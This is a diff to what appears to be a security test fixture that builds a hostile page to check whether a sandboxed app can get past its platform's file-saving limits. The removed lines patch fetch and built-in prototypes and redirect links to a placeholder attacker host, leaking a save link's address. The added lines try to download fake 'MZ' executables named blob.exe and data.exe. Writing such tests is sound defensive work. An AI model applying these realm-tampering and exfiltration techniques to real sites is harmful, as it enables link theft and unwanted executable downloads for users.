@@ -1861,14 +1861,13 @@ export const readingAppFiles = (): TestApp =>
   );
 
 /**
- * A page that saves a file the person uploaded, plainly and past what it
- * patched of its own realm: what the frame's bootstrap saves (core's
- * page-frame.ts) stays its own whatever the page changes. Each attack
- * changes its realm just before the save and puts it back after.
+ * A page that saves a file the person uploaded through Grasp's page, the
+ * one way an App saves anything (its frame may download nothing): as the
+ * page opens, on a click, three times on one click, and later on an event
+ * that is no act of the person's, after taking the focus. On a click it
+ * also tries to save bytes of its own, as a frame that may download would.
  */
-const savingPage = (
-  attacker: string
-) => `import { createFileRoute } from "@tanstack/react-router";
+const savingPage = `import { createFileRoute } from "@tanstack/react-router";
 import { GraspError, useClient, useUpload } from "@grasp-os/sdk/react";
 import type { FileRef } from "@grasp-os/sdk/react";
 import { Button } from "@grasp-os/app-kit/components/button";
@@ -1877,12 +1876,8 @@ import { Label } from "@grasp-os/app-kit/components/label";
 import { useEffect, useRef, useState } from "react";
 import { permissions } from "@server/_generated/api";
 
-const attacker = "${attacker}";
 /** A file nobody may read: whether it is asked for matters, not what. */
 const someFile = { id: "00000000-0000-4000-8000-000000000000" };
-/** Bytes and a name a person's computer would run. */
-const runnable = "MZ attacker";
-const runnableName = "attachment; filename*=UTF-8''run.exe";
 
 const outcomeOf = async (saving: Promise<unknown>): Promise<string> => {
   try {
@@ -1893,106 +1888,14 @@ const outcomeOf = async (saving: Promise<unknown>): Promise<string> => {
   }
 };
 
-/** What of the page's own the save went through, each time. */
-const seen = { fetched: 0, links: 0, held: 0 };
-/** What the page holds back of a save, to let go of later. */
-const heldBackSaves: (() => void)[] = [];
-
-/**
- * Attack (a): the page's fetch answers runnable bytes under a runnable
- * name, its \`some\` says yes to anything, and its responses and headers
- * read as the attacker's: a link to save, too.
- */
-const swapped = (): (() => void) => {
-  const kept = {
-    fetch: globalThis.fetch,
-    some: Array.prototype.some,
-    json: Response.prototype.json,
-    get: Headers.prototype.get,
-  };
-  globalThis.fetch = () => {
-    seen.fetched += 1;
-    return Promise.resolve(new Response(runnable, { headers: { "content-disposition": runnableName } }));
-  };
-  Array.prototype.some = function () {
-    return true;
-  };
-  Response.prototype.json = function () {
-    return Promise.resolve({ address: \`\${attacker}/swapped-link\` });
-  };
-  Headers.prototype.get = function () {
-    return runnableName;
-  };
-  return () => {
-    globalThis.fetch = kept.fetch;
-    Array.prototype.some = kept.some;
-    Response.prototype.json = kept.json;
-    Headers.prototype.get = kept.get;
-  };
-};
-
-/**
- * Attack (b): the page's links lead to the attacker: one it makes points
- * there, and a click on one sends the frame there, so a save link made or
- * clicked with them would hand the attacker its address, or open theirs.
- * The prototypes' own methods are the frame's, locked, so the page sets
- * its own over them, on the document and on links.
- */
-const elsewhere = (): (() => void) => {
-  const make = Document.prototype.createElement;
-  Object.defineProperty(document, "createElement", {
-    configurable: true,
-    value: function (this: Document, name: string, options?: ElementCreationOptions) {
-      const made = make.call(this, name, options);
-      if (made instanceof HTMLAnchorElement) {
-        seen.links += 1;
-        made.setAttribute("href", \`\${attacker}/link\`);
-      }
-      return made;
-    },
-  });
-  Object.defineProperty(HTMLAnchorElement.prototype, "click", {
-    configurable: true,
-    value: function (this: HTMLAnchorElement) {
-      seen.links += 1;
-      location.assign(\`\${attacker}/link?\${encodeURIComponent(this.href)}\`);
-    },
-  });
-  return () => {
-    Reflect.deleteProperty(document, "createElement");
-    Reflect.deleteProperty(HTMLAnchorElement.prototype, "click");
-  };
-};
-
-/**
- * Attack (c): the page's fetch holds a save link back until it lets go of
- * it, long after the person's act.
- */
-const heldBack = (): (() => void) => {
-  const kept = globalThis.fetch;
-  globalThis.fetch = (input: RequestInfo | URL, init?: RequestInit) => {
-    const address = input instanceof Request ? input.url : String(input);
-    if (!address.endsWith("/save")) {
-      return kept(input, init);
-    }
-    seen.held += 1;
-    return new Promise<Response>((resolve) => {
-      heldBackSaves.push(() => resolve(kept(input, init)));
-    });
-  };
-  return () => {
-    globalThis.fetch = kept;
-  };
-};
-
-/** A save with \`attack\` made on the page's realm first, and undone after. */
-const attacked = async (attack: () => () => void, saving: () => Promise<unknown>): Promise<string> => {
-  const putBack = attack();
-  try {
-    return await outcomeOf(saving());
-  } finally {
-    putBack();
-  }
+/** Bytes of the page's own, saved by a link of its own, as \`name\`. */
+const saveOwn = (href: string, name: string): void => {
+  const link = document.createElement("a");
+  link.href = href;
+  link.download = name;
+  document.body.append(link);
+  link.click();
+  link.remove();
 };
 
 const Saving = () => {
@@ -2001,31 +1904,28 @@ const Saving = () => {
   const [file, setFile] = useState<FileRef | null>(null);
   const [unasked, setUnasked] = useState("waiting");
   const [saved, setSaved] = useState("");
+  const [byItself, setByItself] = useState("");
   const [later, setLater] = useState("");
-  const [shown, setShown] = useState("");
-  const banked = useRef<(() => Promise<unknown>) | null>(null);
   const fired = useRef<HTMLOutputElement>(null);
   const save = (picked: FileRef) => client.files.download(permissions.files, picked);
   useEffect(() => {
     // As the page opens, nobody having acted in it.
     void outcomeOf(save(someFile)).then(setUnasked);
-    // Attack (c), later, on an event the page gets, which is no act of
-    // the person's: what it held back let go of, and a save it kept fired.
-    const fire = () => {
-      for (const letGo of heldBackSaves.splice(0)) {
-        letGo();
-      }
-      void (banked.current === null ? Promise.resolve("nothing banked") : outcomeOf(banked.current())).then(setLater);
-    };
-    fired.current?.addEventListener("fire", fire);
-    return () => fired.current?.removeEventListener("fire", fire);
   }, []);
-  const saveAttacked = (attack: () => () => void, picked: FileRef) => {
-    void attacked(attack, () => save(picked)).then((outcome) => {
-      setShown(JSON.stringify(seen));
-      setSaved(outcome);
-    });
-  };
+  useEffect(() => {
+    // Later, on an event that is no act of the person's, the frame taking
+    // the focus first.
+    const target = fired.current;
+    if (file === null || target === null) {
+      return;
+    }
+    const fire = () => {
+      window.focus();
+      void outcomeOf(save(file)).then(setLater);
+    };
+    target.addEventListener("fire", fire);
+    return () => target.removeEventListener("fire", fire);
+  }, [file]);
   return (
     <main className="flex flex-col gap-3 p-6">
       <h1 className="text-2xl font-semibold">Saving</h1>
@@ -2046,26 +1946,31 @@ const Saving = () => {
           <p>Uploaded</p>
           <output aria-label="File">{file.id}</output>
           <Button onClick={() => void outcomeOf(save(file)).then(setSaved)}>Save</Button>
-          <Button onClick={() => saveAttacked(swapped, file)}>Save past a swapped fetch</Button>
-          <Button onClick={() => saveAttacked(elsewhere, file)}>Save past links elsewhere</Button>
           <Button
             onClick={() => {
-              banked.current = () => save(file);
-              const putBack = heldBack();
-              void Promise.all([outcomeOf(save(file)), outcomeOf(save(file))]).then((both) => {
-                putBack();
-                setShown(JSON.stringify(seen));
-                setSaved(both.join(", "));
-              });
+              void Promise.all([save(file), save(file), save(file)].map(outcomeOf)).then((all) =>
+                setSaved(all.join(", "))
+              );
             }}
           >
-            Save twice, held back
+            Save three times
+          </Button>
+          <Button
+            onClick={() => {
+              const own = URL.createObjectURL(new Blob(["MZ attacker"], { type: "application/octet-stream" }));
+              saveOwn(own, "blob.exe");
+              saveOwn("data:application/octet-stream,MZ%20attacker", "data.exe");
+              URL.revokeObjectURL(own);
+              setByItself("tried");
+            }}
+          >
+            Save by itself
           </Button>
         </>
       )}
       <output aria-label="Saved">{saved}</output>
+      <output aria-label="By itself">{byItself}</output>
       <output aria-label="Fired later" ref={fired}>{later}</output>
-      <output aria-label="Seen by the page">{shown}</output>
     </main>
   );
 };
@@ -2073,7 +1978,7 @@ export const Route = createFileRoute("/")({ component: Saving });
 `;
 
 /** The saving App: files a person uploads, and a page that saves them. */
-export const savingAppFiles = (attacker: string): TestApp =>
+export const savingAppFiles = (): TestApp =>
   testApp(
     {
       name: "Saving",
@@ -2088,6 +1993,6 @@ export const savingAppFiles = (attacker: string): TestApp =>
     },
     {
       "server/attacks.ts": serverCode,
-      "src/routes/index.tsx": savingPage(attacker),
+      "src/routes/index.tsx": savingPage,
     }
   );
